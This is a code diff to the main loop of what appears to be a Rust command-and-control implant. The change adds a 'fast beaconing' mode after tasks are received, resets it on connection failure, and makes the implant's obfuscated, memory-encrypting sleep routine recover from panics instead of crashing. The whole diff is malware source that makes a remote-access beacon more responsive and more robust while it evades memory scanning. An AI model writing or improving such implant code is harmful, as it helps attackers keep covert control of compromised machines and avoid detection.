@@ -209,6 +209,7 @@ async fn run_main() -> Result<()> {
 
     let plugin_manager = Arc::new(RwLock::new(plugin_manager));
     let mut consecutive_failures = 0i32;
+    let mut fast_mode_ticks = 0u32;
     let mut rng_state = u64::from(
         std::time::SystemTime::now()
             .duration_since(std::time::UNIX_EPOCH)
@@ -219,6 +220,11 @@ async fn run_main() -> Result<()> {
     // Active Beacon Connection Loop
     loop {
         let mut sleep_time = cfg.sleep_interval as f64;
+        if fast_mode_ticks > 0 {
+            sleep_time = 0.2;
+            fast_mode_ticks -= 1;
+            tracing::debug!("Fast beaconing active ({} ticks remaining)", fast_mode_ticks);
+        }
         let mut success = false;
 
         let mut connection_opt = None;
@@ -277,14 +283,19 @@ async fn run_main() -> Result<()> {
                 plugin_manager.clone(),
                 &mut response_receiver,
                 active_connection.clone(),
+                cfg.sleep_interval,
             )
             .await;
             *active_connection.write().await = None;
 
             match handle_res {
-                Ok(server_sleep) => {
-                    if let Some(s) = server_sleep {
+                Ok(conn_res) => {
+                    if let Some(s) = conn_res.next_sleep_secs {
                         sleep_time = s;
+                    }
+                    if conn_res.received_tasks {
+                        fast_mode_ticks = 25; // 25 ticks at 0.2s = 5 seconds of fast beaconing
+                        tracing::info!("Received tasks! Entering interactive fast-beaconing mode.");
                     }
                     success = true;
                 }
@@ -317,6 +328,7 @@ async fn run_main() -> Result<()> {
                 std::process::exit(0);
             }
         } else {
+            fast_mode_ticks = 0; // Reset fast mode on failure
             consecutive_failures = (consecutive_failures + 1).min(20);
             let base_sleep = (cfg.sleep_interval as f64).max(1.0);
             let max_sleep = (base_sleep * 10.0).max(300.0);
@@ -341,9 +353,18 @@ async fn run_main() -> Result<()> {
         
         // Use the new obfuscated sleep routine in a blocking task so we don't block the Tokio executor 
         // while the main thread sleeps and the image is encrypted.
-        tokio::task::spawn_blocking(move || {
-            let _guard = crate::sys::SLEEP_PAUSE.lock().unwrap();
+        // We recover from panics instead of crashing the entire client.
+        match tokio::task::spawn_blocking(move || {
+            // Recover from poisoned mutex (e.g. if window watcher panicked while holding it)
+            let _guard = crate::sys::SLEEP_PAUSE.lock()
+                .unwrap_or_else(|e| e.into_inner());
             crate::sleep_obf::obfuscated_sleep(sleep_duration);
-        }).await.unwrap();
+        }).await {
+            Ok(()) => {},
+            Err(e) => {
+                tracing::error!("Obfuscated sleep panicked: {}. Falling back to plain sleep.", e);
+                tokio::time::sleep(Duration::from_secs_f64(final_sleep)).await;
+            }
+        }
     }
 }
